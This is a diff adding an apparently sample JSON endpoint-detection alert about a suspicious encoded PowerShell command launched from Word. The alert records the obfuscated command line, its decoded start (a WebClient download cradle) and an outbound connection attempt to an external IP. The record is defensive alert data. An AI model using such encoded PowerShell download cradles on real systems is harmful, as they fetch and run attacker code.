@@ -1,0 +1,31 @@
+{
+  "alert_id": "EDR-2024-18847",
+  "timestamp": "2024-01-15T14:23:11Z",
+  "severity": "High",
+  "detection_rule": "Suspicious PowerShell Encoded Command Execution",
+  "host": {
+    "hostname": "WORKSTATION-47",
+    "ip": "10.10.4.47",
+    "os": "Windows 10 22H2",
+    "user": "jsmith",
+    "domain": "CORP"
+  },
+  "process": {
+    "name": "powershell.exe",
+    "pid": 4892,
+    "parent_process": "winword.exe",
+    "parent_pid": 3120,
+    "command_line": "powershell.exe -NoProfile -NonInteractive -EncodedCommand JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ADsA",
+    "decoded_command": "$client = New-Object System.Net.WebClient;",
+    "started_at": "2024-01-15T14:23:09Z"
+  },
+  "network": {
+    "connection_attempted": true,
+    "destination_ip": "203.0.113.42",
+    "destination_port": 443,
+    "geo": "RU"
+  },
+  "file_events": [],
+  "mitre_tags": ["T1059.001", "T1566.001"],
+  "alert_source": "CrowdStrike Falcon"
+}
